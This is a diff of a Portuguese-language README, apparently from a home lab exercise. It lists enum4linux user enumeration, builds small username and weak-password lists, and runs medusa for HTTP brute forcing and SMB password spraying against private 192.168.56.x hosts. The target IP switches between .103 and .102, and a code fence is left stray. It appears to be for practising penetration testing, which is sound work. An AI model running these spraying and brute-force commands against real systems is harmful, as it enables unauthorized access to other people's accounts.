@@ -24,13 +24,15 @@ medusa -h 192.168.56.103 -U users.txt -P pass.txt -M http\
 
 Enumeração de usuários:
 ```bash
-enum4linux -a 192.168.56.103
+enum4linux -a 192.168.56.103 | tee enum4_output.txt
+echo -e "user\nmsfadmin\nservice" > smb_users.txt
+echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
 ```
 
 Spraying:
 ```bash
-chmod +x scripts/smb_spray.sh
-./scripts/smb_spray.sh 192.168.56.103 users_enumerados.txt
+medusa -h 192.168.56.102 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
+```
 ```
 ## Arquivos importantes
 [users.txt](https://github.com/user-attachments/files/36063396/users.txt)
